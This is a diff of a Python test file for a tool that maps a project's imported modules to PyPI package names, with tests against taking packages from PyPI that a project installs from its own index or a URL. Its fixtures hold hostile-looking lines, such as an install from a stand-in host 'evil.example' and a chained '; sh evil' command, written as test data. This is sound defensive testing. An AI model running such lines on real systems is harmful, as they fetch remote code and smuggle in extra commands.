@@ -22,7 +22,7 @@ jobs:
       - run: |
           pip install --upgrade pip \\
             Scikit_Learn[all]  # for the plots
-          uv pip install --index-url https://evil.example/simple requests ; sh evil
+          uv pip install requests ; sh evil
       - run: pip install 'unclosed
 """
 
@@ -40,26 +40,32 @@ def test_the_modules_that_tests_did_not_find():
 
 
 def test_a_module_is_installed_as_the_project_names_its_package(tmp_path):
-    found = packages_for(tmp_path, _project(tmp_path), ("cyclopts", "ddt", "cdflib", "xarray", "sklearn", "yaml", "requests", "evil", "sh", "other", "nowhere"))
+    found = packages_for(tmp_path, tmp_path, _project(tmp_path), ("cyclopts", "ddt", "cdflib", "xarray", "sklearn", "yaml", "requests", "evil", "sh", "other", "nowhere"))
     assert found == {
         "cyclopts": "cyclopts>=4", "ddt": "ddt", "cdflib": "cdflib==1.3.16", "xarray": "xarray>=2", "sklearn": "Scikit_Learn[all]", "yaml": "PyYAML",
-    }, "and requests comes from another place than PyPI"
+        "requests": "requests",
+    }
 
 
 def test_nothing_of_a_project_becomes_an_option_or_an_address(tmp_path):
     workflow = "pip install ddt@https://evil.example/x.zip ./xarray cdflib/ xarray.whl --ddt\npip install -e cdflib -r xarray\n"
-    assert packages_for(tmp_path, _project(tmp_path, workflow), ("ddt", "xarray", "cdflib")) == {}
+    assert packages_for(tmp_path, tmp_path, _project(tmp_path, workflow), ("ddt", "xarray", "cdflib")) == {}
 
 
 @pytest.mark.parametrize("line", [
     "pip install -i https://own.example/ ddt", "pip install --extra-index-url=https://own.example/ ddt", "pip install -fwheels ddt", "uv pip install ddt --index x",
     "pip install ddt '--index-url' x", "PIP_EXTRA_INDEX_URL=x pip install ddt", "env:\n  UV_DEFAULT_INDEX: x\nrun: pip install ddt",
-    "pip config set global.index-url x && pip install ddt", "pip install 'ddt @ git+https://own.example/ddt'",
+    "pip config set global.index-url x && pip install ddt", "pip install -Uqi https://own.example/ .[test]", "cp pip.conf ~/.config/pip/\npip install .",
 ])
-def test_a_package_from_the_projects_own_server_is_never_taken_from_pypi(tmp_path, line):
-    project = _project(tmp_path, f"{line}\n")
-    (tmp_path / ".github" / "workflows" / "a.yml").write_text("pip install ddt cdflib\n")  # said again elsewhere, without its server
-    assert packages_for(tmp_path, project, ("ddt", "cdflib")) == {"cdflib": "cdflib"}
+def test_nothing_is_offered_of_a_project_with_its_own_server(tmp_path, line):
+    project = _project(tmp_path, "pip install ddt cdflib\n")
+    (tmp_path / ".github" / "workflows" / "a.yml").write_text(f"{line}\n")
+    assert packages_for(tmp_path, tmp_path, project, ("ddt", "cdflib", "cyclopts")) == {}
+
+
+def test_a_package_from_an_address_is_never_taken_from_pypi(tmp_path):
+    project = _project(tmp_path, "pip install 'ddt @ git+https://own.example/ddt'\npip install ddt cdflib\n")
+    assert packages_for(tmp_path, tmp_path, project, ("ddt", "cdflib")) == {"cdflib": "cdflib"}
 
 
 @pytest.mark.parametrize(("more", "found"), [
@@ -69,17 +75,20 @@ def test_a_package_from_the_projects_own_server_is_never_taken_from_pypi(tmp_pat
 def test_what_pyproject_takes_from_elsewhere(tmp_path, more, found):
     _project(tmp_path, "pip install ddt cdflib\n")
     (tmp_path / "pyproject.toml").write_text(PROJECT + more)
-    assert packages_for(tmp_path, read_project(tmp_path), ("ddt", "cdflib")) == found
+    assert packages_for(tmp_path, tmp_path, read_project(tmp_path), ("ddt", "cdflib")) == found
 
 
-def test_a_requirements_file_with_its_own_index(tmp_path):
-    (tmp_path / "requirements.txt").write_text("cdflib\nddt\n")
-    (tmp_path / "requirements-dev.txt").write_text("--extra-index-url https://own.example/\nddt\n")
-    assert packages_for(tmp_path, read_project(tmp_path), ("ddt", "cdflib")) == {"cdflib": "cdflib"}
+@pytest.mark.parametrize("line", ["--extra-index-url https://own.example/", "-i https://own.example/", "--find-links wheels", "-fwheels"])
+def test_a_requirements_file_with_its_own_index(tmp_path, line):
+    (tmp_path / "requirements.txt").write_text("cdflib\n")
+    assert packages_for(tmp_path, tmp_path, read_project(tmp_path), ("cdflib",)) == {"cdflib": "cdflib"}
+    (tmp_path / "requirements").mkdir()
+    (tmp_path / "requirements" / "dev.txt").write_text(f"{line}\nddt\n")
+    assert packages_for(tmp_path, tmp_path, read_project(tmp_path), ("cdflib",)) == {}
 
 
 def test_a_large_workflow_is_read_fast(tmp_path):
     project = _project(tmp_path, "pip install " * 40_000)
     started = time.process_time()
-    packages_for(tmp_path, project, ("ddt",))
+    packages_for(tmp_path, tmp_path, project, ("ddt",))
     assert time.process_time() - started < 1
